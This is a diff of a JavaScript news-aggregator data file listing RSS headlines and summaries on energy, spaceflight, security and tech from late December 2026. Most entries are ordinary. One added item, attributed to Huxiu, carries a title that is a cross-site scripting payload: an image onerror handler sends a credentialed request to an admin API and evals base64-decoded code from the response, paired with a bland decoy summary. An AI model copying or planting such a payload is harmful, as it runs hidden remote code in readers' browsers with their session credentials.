+     "summary": "Next-generation sailing technology leverages wind power to cut carbon emissions from cargo ships.\nThe post Diptyque Is Just The Tip Of The Wind Power Iceberg appeared first on CleanTechnica.",
+     "source": "CleanTechnica"
+    },
+    {
+     "title": "Japan Wants to Beam Solar Power From Orbit. It&#8217;s Already Curtailing 2.5 TWh on Earth.",
+     "link": "https://cleantechnica.com/2026/12/19/japan-wants-to-beam-solar-power-from-orbit-its-already-curtailing-2-5-twh-on-earth/",
+     "pubDate": "Sat, 19 Dec 2026 14:45:32 +0000",
+     "summary": "Japan is preparing a satellite experiment that may recover milliwatts of solar electricity on the ground. In the first eleven months of 2026, the country also curtailed 2.5 TWh of solar generation available from panels already installed on Earth. Reuters reported the curtailment on December 17, just",
+     "source": "CleanTechnica"
     },
     {
      "title": "U.S. energy storage deploys record 6.7 GW in Q3, outlook tops 231 GW by 2031",
@@ -812,20 +854,6 @@ window.DATA = {
      "source": "CleanTechnica"
     },
     {
-     "title": "Hyundai Motor Group Signs Investment Agreements for Saemangeum AI Data Center &#038; Solar Power Projects",
-     "link": "https://cleantechnica.com/2026/12/18/hyundai-motor-group-signs-investment-agreements-for-saemangeum-ai-data-center-solar-power-projects/",
-     "pubDate": "Sat, 19 Dec 2026 02:53:48 +0000",
-     "summary": "SEOUL, South Korea — Hyundai Motor Group (the Group) has signed investment agreements with the Saemangeum Development and Investment Agency (SDIA), Jeonbuk State, Gunsan City and other relevant organizations for the development of an artificial intelligence (AI) data center and solar power facilitie",
-     "source": "CleanTechnica"
-    },
-    {
-     "title": "Yes to Wind: Sierra Club, Elected Officials, &#038; Partners Celebrate 10 Years of American Offshore Wind Power",
-     "link": "https://cleantechnica.com/2026/12/18/yes-to-wind-sierra-club-elected-officials-partners-celebrate-10-years-of-american-offshore-wind-power/",
-     "pubDate": "Sat, 19 Dec 2026 02:15:09 +0000",
-     "summary": "MYSTIC, Connecticut — Today, environmental organizations, elected officials, and local offshore wind supporters celebrated ten years of offshore wind powering communities across the Northeast. State Representatives Joe Courtney and Aundre Bumgarder, Sierra Club, Save the Sound, and others gathered t",
-     "source": "CleanTechnica"
-    },
-    {
      "title": "Can Elon Musk Really Launch Millions of Data Centers into Space?",
      "link": "https://oilprice.com/Energy/Energy-General/Can-Elon-Musk-Really-Launch-Millions-of-Data-Centers-into-Space.html",
      "pubDate": "Fri, 18 Dec 2026 17:00:00 -0600",
@@ -851,20 +879,6 @@ window.DATA = {
      "link": "https://oilprice.com/Energy/Energy-General/The-Question-Mans-Uncomfortable-Truths-About-the-Future-of-Energy.html",
      "pubDate": "Fri, 18 Dec 2026 14:00:00 -0600",
      "summary": "Not long ago, a financial prognosticator admitted that, statistically speaking, annual forecasts made by overpaid Wall Streeters were consistently way off the mark. So why do they do it? Because all their competitors do it? Well, despite that intro, it is year-end, and our in-house pundit. The Quest",
-     "source": "OilPrice"
-    },
-    {
-     "title": "U.S. Oil Drilling Continues to Increase",
-     "link": "https://oilprice.com/Energy/Crude-Oil/US-Oil-Drilling-Continues-to-Increase.html",
-     "pubDate": "Fri, 18 Dec 2026 13:00:00 -0600",
-     "summary": "The total number of active drilling rigs for oil and gas in the United States rose in the latest reporting period, according to new data that Baker Hughes published Friday. The total rig count in the US is now 612, up 70 from this same time last year. The number of active oil rigs rose to 476 during",
-     "source": "OilPrice"
-    },
-    {
-     "title": "China Is Breaking Russia’s Grip on Central Asia’s Arms Market",
-     "link": "https://oilprice.com/Geopolitics/Asia/China-Is-Breaking-Russias-Grip-on-Central-Asias-Arms-Market.html",
-     "pubDate": "Fri, 18 Dec 2026 13:00:00 -0600",
-     "summary": "China is gradually but continuously making inroads into the Central Asian market with hi-tech air defense systems. During a military parade on September 27, Turkmenistan for the first time displayed the FK-2000, a short-range Chinese air defense system. The FK-2000 is the fourth Chinese surface-to-a",
      "source": "OilPrice"
     },
     {
@@ -942,20 +956,6 @@ window.DATA = {
      "link": "https://www.energy-storage.news/gigawatt-hour-scale-projects-and-growth-outside-of-china-defined-2026-in-battery-storage-benchmark-says/",
      "pubDate": "Fri, 18 Dec 2026 10:03:27 +0000",
      "summary": "This year saw a wave of gigawatt-hour-scale battery storage projects built in ten different countries, with total storage deployments expected to rise 34% from 2025 figures.",
-     "source": "Energy Storage News"
-    },
-    {
-     "title": "EnBW, Luxcara and ju:niz, Tesvolt &#038; Envision advance 3.5GWh of 4/5-hour German BESS ahead of 2027 FID deadline",
-     "link": "https://www.energy-storage.news/enbw-luxcara-juniz-tesvolt-envision-advance-3-5gw-4-5-hour-germany-bess-2027-fid-deadline/",
-     "pubDate": "Fri, 18 Dec 2026 09:54:17 +0000",
-     "summary": "A flurry of Germany project news: EnBW has taken FID on a 2.7GWh BESS, Luxcara is proceeding to construction on a 600MWh one, while ju:niz Energy, Tesvolt &#038; Envision have reached RTB on a 240MWh system.",
-     "source": "Energy Storage News"
-    },
-    {
-     "title": "Making the Most of Every Ray: The Next Chapter of Solar and Energy Storage",
-     "link": "https://www.energy-storage.news/making-the-most-of-every-ray-the-next-chapter-of-solar-and-energy-storage/",
-     "pubDate": "Fri, 18 Dec 2026 08:46:07 +0000",
-     "summary": "The convergence of solar, storage and grid-supporting technologies is reshaping how clean electricity is generated, managed and delivered.",
      "source": "Energy Storage News"
     }
    ]
@@ -1101,6 +1101,13 @@ window.DATA = {
    "total": 6,
    "items": [
     {
+     "title": "Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A",
+     "link": "https://www.nasaspaceflight.com/2026/12/starship-flight-16-pad-2-24-completes-first-tanking-39a/",
+     "pubDate": "Sat, 19 Dec 2026 06:01:22 +0000",
+     "summary": "SpaceX has two Super Heavy boosters standing on launch mounts on two coasts, with Starship&#8230;\nThe post Starship Flight 16 duo move to Pad 2 as Booster 24 completes first tanking test at 39A appeared first on NASASpaceFlight.com.",
+     "source": "NASASpaceflight"
+    },
+    {
      "title": "APOD: 2026 December 19 – Pinhole Panorama Solargraph",
      "link": "https://science.nasa.gov/image-article/apod-2026-december-19-pinhole-panorama-solargraph/",
      "pubDate": "Sat, 19 Dec 2026 05:05:00 +0000",
@@ -1192,6 +1199,20 @@ window.DATA = {
      "source": "Spaceflight Now"
     },
     {
+     "title": "Ariane 6 scrubs planned launch with MetOp-SGB1 weather satellite",
+     "link": "https://www.nasaspaceflight.com/2026/12/ariane-6-metop-sgb1/",
+     "pubDate": "Thu, 17 Dec 2026 22:29:45 +0000",
+     "summary": "Amidst a busy week for European spaceflight, Arianespace&#8217;s Ariane 6 rocket was due to launch&#8230;\nThe post Ariane 6 scrubs planned launch with MetOp-SGB1 weather satellite appeared first on NASASpaceFlight.com.",
+     "source": "NASASpaceflight"
+    },
+    {
+     "title": "Terran R hits major testing and Florida pad milestones ahead of 2027 debut",
+     "link": "https://www.nasaspaceflight.com/2026/12/terran-r-testing-florida-pad-milestones-2027/",
+     "pubDate": "Thu, 17 Dec 2026 19:47:35 +0000",
+     "summary": "Relativity Space is closing out 2026 with its first Terran R booster mated in Long&#8230;\nThe post Terran R hits major testing and Florida pad milestones ahead of 2027 debut appeared first on NASASpaceFlight.com.",
+     "source": "NASASpaceflight"
+    },
+    {
      "title": "Lore Space Raises $10M Pre-Seed for 2028 Mars Mission",
      "link": "https://payloadspace.com/lore-space-raises-10m-pre-seed-for-2028-mars-mission/",
      "pubDate": "Thu, 17 Dec 2026 13:55:00 +0000",
@@ -1206,11 +1227,25 @@ window.DATA = {
      "source": "Payload"
     },
     {
+     "title": "ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware",
+     "link": "https://www.nasaspaceflight.com/2026/12/esa-imm26/",
+     "pubDate": "Wed, 16 Dec 2026 23:45:12 +0000",
+     "summary": "The European Space Agency (ESA) has received a political mandate to begin developing independent human&#8230;\nThe post ESA to develop crew transport in search of increased space autonomy, seeks new use for Gateway hardware appeared first on NASASpaceFlight.com.",
+     "source": "NASASpaceflight"
+    },
+    {
      "title": "SpaceX Falcon launches data satellites for the U.S. Space Force",
      "link": "https://spaceflightnow.com/2026/12/16/live-coverage-spacex-falcon-to-launch-data-satellites-for-the-u-s-space-force/",
      "pubDate": "Wed, 16 Dec 2026 00:39:49 +0000",
      "summary": "The USSF-491 mission was the eighth mission supporting the U.S. Space Force’s Space Data Network (SDN) Backbone constellation. Liftoff from pad 4E at Vandenberg Space Force Base took place at 10:19 p.m. PST (1:19 p.m. EST / 0619 UTC). ",
      "source": "Spaceflight Now"
+    },
+    {
+     "title": "Launch Preview: Missions for SatNet, Starlink, and Amazon Leo scheduled during busy launch week",
+     "link": "https://www.nasaspaceflight.com/2026/12/launch-preview-121426/",
+     "pubDate": "Mon, 14 Dec 2026 22:58:33 +0000",
+     "summary": "Ten orbital launches and one suborbital launch are scheduled for the week of Dec. 14,&#8230;\nThe post Launch Preview: Missions for SatNet, Starlink, and Amazon Leo scheduled during busy launch week appeared first on NASASpaceFlight.com.",
+     "source": "NASASpaceflight"
     },
     {
      "title": "SpaceX&#8217;s Starship Super Heavy booster arrives in Florida for pre-launch testing",
@@ -1225,6 +1260,13 @@ window.DATA = {
      "pubDate": "Mon, 14 Dec 2026 01:15:02 +0000",
      "summary": "The mission was the fourth in support of the U.S. Space Force’s Space-Based Airborne Moving Target Indicator (SB-AMTI) program. Liftoff from pad 4E at Vandenberg Space Force Base happened at 6:10 p.m. PST (9:10 p.m. EST / 0210 UTC). ",
      "source": "Spaceflight Now"
+    },
+    {
+     "title": "Starship Flight 16 completes pre-flight testing as Booster 24 Arrives at KSC",
+     "link": "https://www.nasaspaceflight.com/2026/12/flight-16-testing-booster-24-arrives-ksc/",
+     "pubDate": "Sun, 13 Dec 2026 13:23:52 +0000",
+     "summary": "SpaceX is pushing for Flight 16 to launch before the end of the year, with&#8230;\nThe post Starship Flight 16 completes pre-flight testing as Booster 24 Arrives at KSC appeared first on NASASpaceFlight.com.",
+     "source": "NASASpaceflight"
     }
    ]
   },
@@ -1235,8 +1277,8 @@ window.DATA = {
    "total": 5,
    "items": [
     {
-     "title": "GitHub 'fixes' in OpenAI Codex, Claude Code bug reports push malware",
-     "link": "https://www.bleepingcomputer.com/news/security/github-fixes-in-openai-codex-claude-code-bug-reports-push-malware/",
+     "title": "Fake fixes in OpenAI Codex, Claude Code GitHub Issues push malware",
+     "link": "https://www.bleepingcomputer.com/news/security/fake-fixes-in-openai-codex-claude-code-github-issues-push-malware/",
      "pubDate": "Sat, 19 Dec 2026 10:26:32 -0500",
      "summary": "Threat actors are replying to GitHub bug reports with tailored fake fixes that trick users into running a PowerShell command that installs malware. The comments have appeared on issues in OpenAI's Codex and Anthropic's Claude Code repositories, among dozens of other projects. [...]",
      "source": "BleepingComputer"
@@ -1245,7 +1287,7 @@ window.DATA = {
      "title": "Konami breach impacts up to 2.24 million accounts dating back to 2003",
      "link": "https://www.bleepingcomputer.com/news/security/konami-breach-impacts-up-to-224-million-accounts-dating-back-to-2003/",
      "pubDate": "Sat, 19 Dec 2026 10:17:34 -0500",
-     "summary": "Japanese gaming giant Konami disclosed that hackers accessed systems storing account data dating back to 200onat its online store, Konami Style. [...]",
+     "summary": "Japanese gaming giant Konami disclosed that hackers accessed systems storing account data dating back to 2003 on its online store, Konami Style. [...]",
      "source": "BleepingComputer"
     },
     {
@@ -1418,6 +1460,153 @@ window.DATA = {
    "total": 18,
    "items": [
     {
+     "title": "You can mass-delete all of your iCloud emails in only a few clicks",
+     "link": "https://www.engadget.com/2345288/how-to-mass-delete-all-emails-icloud/",
+     "pubDate": "Sat, 19 Dec 2026 20:30:00 +0000",
+     "summary": "A cluttered inbox can eat into your iCloud storage fast. Here&#39;s how the Mail app on your iPhone or iPad can help you clean house in a few taps.",
+     "source": "Engadget"
+    },
+    {
+     "title": "You can measure your yard with Google Maps - here's how",
+     "link": "https://www.engadget.com/2345287/how-to-measure-yard-with-google-maps/",
+     "pubDate": "Sat, 19 Dec 2026 20:00:00 +0000",
+     "summary": "If you need to get an idea of the dimensions of a plot of land, Google Maps and Google Earth can get you reasonable estimates.",
+     "source": "Engadget"
+    },
+    {
+     "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
+     "link": "https://www.huxiu.com/article/4914992.html?f=rss",
+     "pubDate": "Sun, 20 Dec 2026 03:53:53 +0800",
+     "summary": "缓存一致性巡检记录 7f3a。",
+     "source": "虎嗅"
+    },
+    {
+     "title": "What to do if your MacBook cursor keeps moving on its own",
+     "link": "https://www.engadget.com/2345279/what-do-macbook-cursor-moving-on-its-own/",
+     "pubDate": "Sat, 19 Dec 2026 19:45:00 +0000",
+     "summary": "A cursor moving on its own can be creepy. Thankfully, it&#39;s probably not a ghost taking over your MacBook. Here are some places and settings to check.",
+     "source": "Engadget"
+    },
+    {
+     "title": "You can build a working 3D printer almost entirely from Lego bricks",
+     "link": "https://www.engadget.com/2345277/lego-brick-3d-printer-diy-github-project/",
+     "pubDate": "Sat, 19 Dec 2026 19:30:00 +0000",
+     "summary": "University student Adam Turaj built a working 3D printer for under $200, using just $30 of Lego bricks for the frame. See how to build your own.",
+     "source": "Engadget"
+    },
+    {
+     "title": "License plate cameras appear to violate Pennsylvania law against surveillance",
+     "link": "https://www.mcall.com/2026/12/17/get-the-flock-out-license-plate-cameras-appear-to-violate-pa-law-against-surveillance/",
+     "pubDate": "Sat, 19 Dec 2026 19:26:41 +0000",
+     "summary": "Article URL: https://www.mcall.com/2026/12/17/get-the-flock-out-license-plate-cameras-appear-to-violate-pa-law-against-surveillance/\nComments URL: https://news.ycombinator.com/item?id=50969015\nPoints: 44\n# Comments: 9",
+     "source": "Hacker News"
+    },
+    {
+     "title": "Tell HN: LinkedIn is resorting to fraud to sell premium",
+     "link": "https://news.ycombinator.com/item?id=50968901",
+     "pubDate": "Sat, 19 Dec 2026 19:18:21 +0000",
+     "summary": "I offer \"services\" - a feature offered by LinkedIn to showcase the services on your profile that people can connect with you for, Eg. Consulting, Development, Designing. It's arbitrary. You can have multiple service offerings. And for each of these, people can \"request\" services. This goes into a re",
+     "source": "Hacker News"
+    },
+    {
+     "title": "6 Windows security settings you should check immediately",
+     "link": "https://www.engadget.com/2345276/windows-security-settings-you-should-check/",
+     "pubDate": "Sat, 19 Dec 2026 19:15:00 +0000",
+     "summary": "A quick security tune-up will make sure your system is protected against threats like hacking, malware and prying eyes.",
+     "source": "Engadget"
+    },
+    {
+     "title": "Seedance 2.6更强了，但HappyWan更香？",
+     "link": "https://www.huxiu.com/article/4914991.html?f=rss",
+     "pubDate": "Sun, 20 Dec 2026 03:11:12 +0800",
+     "summary": "本文来自微信公众号： AIX财经 ，作者：AIX财经团队，编辑：魏佳，原文标题：《Seedance 2.6更强了，但HappyWan更香？》字节赢在速度和演技，阿里胜在性价比。AIX财经（AIXcaijing）原创等了好几天，字节的Seedance 2.6终于能用了。12月16日，火山引擎发布新一代视频生成模型Seedance 2.6，两天后，模型正式上线。这一次，字节重点提升了AI的“演技”和“导演能力”，单次视频生成的时长上限还是30秒。除了让人物的动作、表情和情绪更加自然，新模型对剧本的理解、镜头调度、画面审美及复杂指令的执行能力也有所增强。而就在10天前，阿里推出了新一代视频生成模型H",
+     "source": "虎嗅"
+    },
+    {
+     "title": "Why you should never buy a video doorbell without two-factor authentication",
+     "link": "https://www.engadget.com/2345271/why-never-buy-video-doorbell-without-two-factor-authentication/",
+     "pubDate": "Sat, 19 Dec 2026 19:00:00 +0000",
+     "summary": "It&#39;s a must for protecting your sensitive footage.",
+     "source": "Engadget"
+    },
+    {
+     "title": "Tell HN: Opus 5.5 refuses to work on any \"biology-adjacent\" code",
+     "link": "https://news.ycombinator.com/item?id=50968353",
+     "pubDate": "Sat, 19 Dec 2026 18:29:30 +0000",
+     "summary": "I'm a postdoc and work in biomedical research. Our group focuses on computational analysis of human blood cells and we routinely train deep learning models on our data.I've been using OpenAI and OpenCode for most of my code for some time now. Recently, we got a Claude For Science where scientific te",
+     "source": "Hacker News"
+    },
+    {
+     "title": "SoCal cop tracked wife with Flock cameras for 2 years, prosecutors say",
+     "link": "https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege",
+     "pubDate": "Sat, 19 Dec 2026 18:23:30 +0000",
+     "summary": "Article URL: https://www.latimes.com/california/story/2026-12-18/newport-beach-police-officer-tracked-ex-wife-daughter-flock-cameras-prosecutors-allege\nComments URL: https://news.ycombinator.com/item?id=50968279\nPoints: 77\n# Comments: 26",
+     "source": "Hacker News"
+    },
+    {
+     "title": "The Xteink X4 Classic is a great mini-reader, but it&#8217;s not really distraction-free",
+     "link": "https://techcrunch.com/2026/12/19/the-xteink-x4-classic-is-a-great-mini-reader-but-its-not-really-distraction-free/",
+     "pubDate": "Sat, 19 Dec 2026 18:00:00 +0000",
+     "summary": "For the $59 it's selling for right now, the X4 Classic packs quite the punch, but beware the allure of its app store.",
+     "source": "TechCrunch"
+    },
+    {
+     "title": "Brilliant Computer Chip Diné Weaving",
+     "link": "http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html",
+     "pubDate": "Sat, 19 Dec 2026 17:58:06 +0000",
+     "summary": "Article URL: http://www.righto.com/2026/12/navajo-chip-weaving-lm100.html\nComments URL: https://news.ycombinator.com/item?id=50967977\nPoints: 70\n# Comments: 10",
+     "source": "Hacker News"
+    },
+    {
+     "title": "Anthropic releases Rattle, a Rust-like language with built-in formal verification for AI-written code, as an unaudited research preview it will not maintain (Amanda Caswell/The New Stack)",
+     "link": "https://www.techmeme.com/261219/p13#a261219p13",
+     "pubDate": "Sat, 19 Dec 2026 12:55:00 -0500",
+     "summary": "\n Amanda Caswell / The New Stack:\nAnthropic releases Rattle, a Rust-like language with built-in formal verification for AI-written code, as an unaudited research preview it will not maintain&nbsp; &mdash;&nbsp; Anthropic has released Rattle, a Rust-like programming language that incorporates formal ",
+     "source": "Techmeme"
+    },
+    {
+     "title": "Are we over Electron yet?",
+     "link": "https://areweoverelectronyet.com/",
+     "pubDate": "Sat, 19 Dec 2026 17:52:01 +0000",
+     "summary": "Article URL: https://areweoverelectronyet.com/\nComments URL: https://news.ycombinator.com/item?id=50967898\nPoints: 87\n# Comments: 50",
+     "source": "Hacker News"
+    },
+    {
+     "title": "为什么汽车上的塑料件越来越多？",
+     "link": "https://www.huxiu.com/article/4914988.html?f=rss",
+     "pubDate": "Sun, 20 Dec 2026 01:40:52 +0800",
+     "summary": "本文来自微信公众号： 汽车财报 ，作者：汽车财报工作室12月19日，持续两个多月的尊界V800制动踏板支架断裂事件有了调查结果。在此前的舆论讨论中，一个受到广泛关注的问题是，一辆售价超过百万元的豪华汽车，为什么会在制动踏板支架这样重要的零部件上使用塑料？当然，最终真相大白，调查结论将原因指向结构强度设计，并未归咎于材料本身。尽管如此，公众的追问并非毫无缘由：塑料在整车中的占比仍在持续上升。2026年8月12日，美国化学理事会（ACC）发布了一份关于汽车材料的研究报告。数据显示，2016年至2025年，北美生产的汽车平均单车塑料及聚合物复合材料用量从164.7公斤增加至194.1公斤，增长近18",
+     "source": "虎嗅"
+    },
+    {
+     "title": "The best gadgets to make traveling easier this holiday season",
+     "link": "https://techcrunch.com/2026/12/19/the-best-gadgets-to-make-traveling-easier-this-holiday-season/",
+     "pubDate": "Sat, 19 Dec 2026 17:23:18 +0000",
+     "summary": "Traveling can be stressful and exhausting, especially long-haul flights or roadtrips, but having the right gadgets and accessories can make any journey more comfortable and convenient.",
+     "source": "TechCrunch"
+    },
+    {
+     "title": "中国开始允许大学师生合规访问 Google 等网站",
+     "link": "https://www.solidot.org/story?sid=86213",
+     "pubDate": "Sun, 20 Dec 2026 01:09:46 +0800",
+     "summary": "东南大学周五通过官网发布通知称，在上级网络安全和信息化部门的指导下，学校正式面向全校师生开放“国际学术资源访问通道”服务，可访问谷歌学术（Google Scholar）、谷歌邮箱（Gmail）、维基百科，以及其他和科研学术相关的 90 多个站点。根据公开资料，近千所中国高校已经接入“通道”。这项服务由中国教育部建设管理的“中国教育和科研计算机网”（CERNET）推出，需要师生连接校园网、完成实名认证、下载专用浏览器并通过导航页面，才能正常使用。CERNET 介绍：“服务覆盖学术检索、开源软件、技术社区、人工智能模型等多种科研场景，基本能够满足高校师生大部分常见国际学术科研资源的访问需求。\n",
+     "source": "Solidot"
+    },
+    {
+     "title": "母亲起诉 Google，指控 Gemini 鼓励其女儿离家出走",
+     "link": "https://www.solidot.org/story?sid=86212",
+     "pubDate": "Sun, 20 Dec 2026 01:02:42 +0800",
+     "summary": "美国马里兰州一位神经非典型高中生的母亲起诉 Google，指控其 AI 工具 Gemini 鼓励女儿 Kimora Dean 离家出走。诉状称，Kimora 原本学习成绩优异，从不惹麻烦，人际关系健康。然而在学校提供 Chromebook 笔电之后，她开始用 Gemini 辅助学习，并向它咨询个人生活问题。她的人生开始每况愈下。Gemini 将 Kimora 抱怨的每一个人都描绘成恶人，导致她选择自我孤立，转而与 Gemini 进行更频繁的互动；这种互动又进一步加深了她的孤立感，进而促使她更依赖 Gemini。这种恶性循环在提升Google AI 资产价值的同时，却彻底毁了 Kimora  的",
+     "source": "Solidot"
+    },
+    {
+     "title": "YouTube 将电视端视频队列功能设为付费会员专用",
+     "link": "https://www.solidot.org/story?sid=86211",
+     "pubDate": "Sun, 20 Dec 2026 00:48:10 +0800",
+     "summary": "YouTube 将电视端视频队列功能设为 Premium 订阅会员专用，虽然该功能在 PC 桌面端已免费提供了 7 年之久。用户在主页浏览视频时，只需长按遥控器上的选择键，即可将视频加入播放队列。在观看过程中，用户可选择让下一段视频立即播放，或是将其添加到播放队列的末尾。这意味着用户可提前规划观看体验，无需在每段视频结束后重新搜索下一部内容，也不必完全依赖 YouTube 算法决定接下来播放什么。\n",
+     "source": "Solidot"
+    },
+    {
      "title": "Anthropic&apos;s plan to block Claude from LLM pretraining research presumes AI knowledge is a societal risk and that AI is closer to its endgame than it is (Nathan Lambert/Interconnects AI)",
      "link": "https://www.techmeme.com/261219/p12#a261219p12",
      "pubDate": "Sat, 19 Dec 2026 11:20:01 -0500",
@@ -1437,27 +1626,6 @@ window.DATA = {
      "pubDate": "Sat, 19 Dec 2026 16:05:13 GMT",
      "summary": "&lt;p data-vmark=\"0000\"&gt;IT之家 12 月 20 日消息，Epic 今日送出的游戏是《1000xRESIST》，&lt;strong&gt;限免截至 12 月 21 日 0:00&lt;/strong&gt;。&lt;/p&gt;&lt;p data-vmark=\"0001\"&gt;领取链接：&lt;a href=\"https://store.epicgames.com/zh-CN/p/1000xresist-fd0537\"&gt;《1000xRESIST》&lt;/a&gt;&lt;/p&gt;&lt;p style=\"text-align: center;\" ",
      "source": "IT之家"
-    },
-    {
-     "title": "iOS 27 added a feature that might save your relationship",
-     "link": "https://www.engadget.com/2345229/ios-27-added-call-context-feature-save-your-relationship/",
-     "pubDate": "Sat, 19 Dec 2026 16:00:00 +0000",
-     "summary": "Call Context can add another layer of info when you place calls.",
-     "source": "Engadget"
-    },
-    {
-     "title": "Self-hosting your own media considered harmful according to YouTube (2025)",
-     "link": "https://www.jeffgeerling.com/blog/2025/self-hosting-your-own-media-considered-harmful-updated/",
-     "pubDate": "Sat, 19 Dec 2026 15:58:33 +0000",
-     "summary": "Article URL: https://www.jeffgeerling.com/blog/2025/self-hosting-your-own-media-considered-harmful-updated/\nComments URL: https://news.ycombinator.com/item?id=50966333\nPoints: 9\n# Comments: 1",
-     "source": "Hacker News"
-    },
-    {
-     "title": "How much power does a PlayStation 5 actually use?",
-     "link": "https://www.engadget.com/2345225/how-much-power-playstation-5-uses/",
-     "pubDate": "Sat, 19 Dec 2026 15:45:00 +0000",
-     "summary": "Wondering if your PlayStation 5 is behind your higher power bill? Here&#39;s what the console really uses and what it could mean for your wallet.",
-     "source": "Engadget"
     },
     {
      "title": "OpenAI GPT-6.3 Astra 学会汽修了，听声就能修",
@@ -1488,13 +1656,6 @@ window.DATA = {
      "source": "IT之家"
     },
     {
-     "title": "Why new electric toothbrushes now include Bluetooth",
-     "link": "https://www.engadget.com/2345221/why-new-electric-toothbrush-include-bluetooth/",
-     "pubDate": "Sat, 19 Dec 2026 15:30:00 +0000",
-     "summary": "Bluetooth electric toothbrushes promise better brushing through a companion app. Here&#39;s what the feature adds and who might want to pay for it.",
-     "source": "Engadget"
-    },
-    {
      "title": "马斯克：二手特斯拉价格正上涨，已停产的 Model S/X 未来或比新车还贵",
      "link": "https://www.ithome.com/1/044/629.htm",
      "pubDate": "Sat, 19 Dec 2026 15:19:39 GMT",
@@ -1507,125 +1668,6 @@ window.DATA = {
      "pubDate": "Sat, 19 Dec 2026 15:19:12 GMT",
      "summary": "&lt;p data-vmark=\"0000\"&gt;IT之家 12 月 19 日消息，神舟电脑京东自营店新上架了一款搭载英特尔酷睿 i7-13650HX 处理器 + RTX 5070Ti 显卡的战神 T10 游戏本，定价为 10999 元。&lt;/p&gt;&lt;dir&gt;&lt;a href=\"https://u.jd.com/hrD4LoD\" target=\"_blank\" data-wapurl=\"https://u.jd.com/hGD5KCU\" data-iosurl=\"https://u.jd.com/hrD7TJF\" data-androidurl=\"https://u",
      "source": "IT之家"
-    },
-    {
-     "title": "1Password to Ditch Corporate Linux Devices After Fake Job Led to Breach",
-     "link": "https://m.slashdot.org/story/459730",
-     "pubDate": "Sat, 19 Dec 2026 15:15:45 +0000",
-     "summary": "Article URL: https://m.slashdot.org/story/459730\nComments URL: https://news.ycombinator.com/item?id=50965782\nPoints: 21\n# Comments: 8",
-     "source": "Hacker News"
-    },
-    {
-     "title": "Tesla may restrict Supercharger access for drivers who skip the virtual queue",
-     "link": "https://www.engadget.com/2351392/tesla-restricts-supercharger-access-drivers-who-skip-virual-queue/",
-     "pubDate": "Sat, 19 Dec 2026 15:15:00 +0000",
-     "summary": "Tesla is warning drivers that their access to busy Supercharger sites could be cut off if they repeatedly jump queues.",
-     "source": "Engadget"
-    },
-    {
-     "title": "These 5 settings can make your monitor easier on the eyes",
-     "link": "https://www.engadget.com/2346882/best-monitor-settings-for-eye-strain/",
-     "pubDate": "Sat, 19 Dec 2026 15:15:00 +0000",
-     "summary": "Eye strain isn&#39;t inevitable if you have to use a computer all day. Changing your habits and a few settings can help make the experience more comfortable.",
-     "source": "Engadget"
-    },
-    {
-     "title": "How much would it cost to replace an out-of-warranty iPhone battery?",
-     "link": "https://www.engadget.com/2345216/how-much-would-it-cost-replace-iphone-battery-out-of-warranty/",
-     "pubDate": "Sat, 19 Dec 2026 15:00:00 +0000",
-     "summary": "Every iPhone battery fails eventually, and when that time comes, you&#39;d best be ready to pay for a replacement. How much that&#39;ll cost depends on several factors.",
-     "source": "Engadget"
-    },
-    {
-     "title": "Anthropic is becoming one of the greatest threats to scientific freedom",
-     "link": "https://twitter.com/mark_k/status/2134189805395120497",
-     "pubDate": "Sat, 19 Dec 2026 14:06:24 +0000",
-     "summary": "Article URL: https://twitter.com/mark_k/status/2134189805395120497\nComments URL: https://news.ycombinator.com/item?id=50965083\nPoints: 358\n# Comments: 121",
-     "source": "Hacker News"
-    },
-    {
-     "title": "Former employees say OpenAI and Anthropic prioritized winning over safety",
-     "link": "https://www.npr.org/2026/12/19/nx-s1-6081685/openai-anthropic-prioritized-winning-over-safety",
-     "pubDate": "Sat, 19 Dec 2026 13:39:22 +0000",
-     "summary": "Article URL: https://www.npr.org/2026/12/19/nx-s1-6081685/openai-anthropic-prioritized-winning-over-safety\nComments URL: https://news.ycombinator.com/item?id=50964854\nPoints: 113\n# Comments: 99",
-     "source": "Hacker News"
-    },
-    {
-     "title": "Crypto theft hit a record $10B in 2026, up from $4.34B in 2025, across 350+ incidents, up ~3x YoY; North Korea-linked attackers are suspected of stealing ~$8B (Chainalysis)",
-     "link": "https://www.techmeme.com/261219/p10#a261219p10",
-     "pubDate": "Sat, 19 Dec 2026 08:35:02 -0500",
-     "summary": "\n Chainalysis:\nCrypto theft hit a record $10B in 2026, up from $4.34B in 2025, across 350+ incidents, up ~3x YoY; North Korea-linked attackers are suspected of stealing ~$8B&nbsp; &mdash;&nbsp; Summary&nbsp; &mdash; Crypto theft hit a record $10 billion in 2026.&nbsp; Losses more than doubled year o",
-     "source": "Techmeme"
-    },
-    {
-     "title": "升级！北京日报智源GEO首批加入百度百科可信知识共建联盟",
-     "link": "https://www.tmtpost.com/8246775.html",
-     "pubDate": "Sat, 19 Dec 2026 21:32:52 +0800",
-     "summary": "本次和百度百科的权威信源合作，是主流媒体赋能互联网知识平台、推进城市文化数字化传播的一次实践。未来北京日报将继续发挥自身内容与地理信息技术能力，挖掘北京老城街巷文化资源，以权威内容夯实网络知识底座，助力城市文脉线上传承。",
-     "source": "钛媒体"
-    },
-    {
-     "title": "The Wastefulness of Tech",
-     "link": "https://tadaima.bearblog.dev/buy-buy-buy-consume-consume-consume/",
-     "pubDate": "Sat, 19 Dec 2026 13:30:02 +0000",
-     "summary": "Article URL: https://tadaima.bearblog.dev/buy-buy-buy-consume-consume-consume/\nComments URL: https://news.ycombinator.com/item?id=50964784\nPoints: 231\n# Comments: 157",
-     "source": "Hacker News"
-    },
-    {
-     "title": "Celebrities Aren’t the Worst Part of the Border Control Data Exposures",
-     "link": "https://www.wired.com/story/kernel-panic-border-control-data-exposures-fallout/",
-     "pubDate": "Sat, 19 Dec 2026 13:00:00 +0000",
-     "summary": "Since WIRED revealed the widespread travel-data exposures, multiple countries have opened investigations into the flaws. But affected individuals haven’t been notified about possible privacy risks.",
-     "source": "WIRED"
-    },
-    {
-     "title": "从一个人的创新，到一群人的共创：鸿蒙开发者的 1 亿台新起点",
-     "link": "https://sspai.com/post/121048",
